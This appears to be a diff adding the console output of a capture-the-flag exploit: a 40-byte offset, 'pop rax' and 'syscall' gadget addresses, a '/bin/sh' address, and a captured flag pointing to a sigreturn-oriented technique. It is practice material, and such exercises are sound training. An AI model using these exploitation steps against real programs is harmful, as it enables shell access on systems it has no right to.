@@ -1,0 +1,4 @@
+[*] offset 40, pop rax 0x00000000004011c5, syscall 0x00000000004011c7, /bin/sh 0x402008
+Say something:
+FLAG{sigreturn_sets_every_register}
+[+] FLAG: FLAG{sigreturn_sets_every_register}
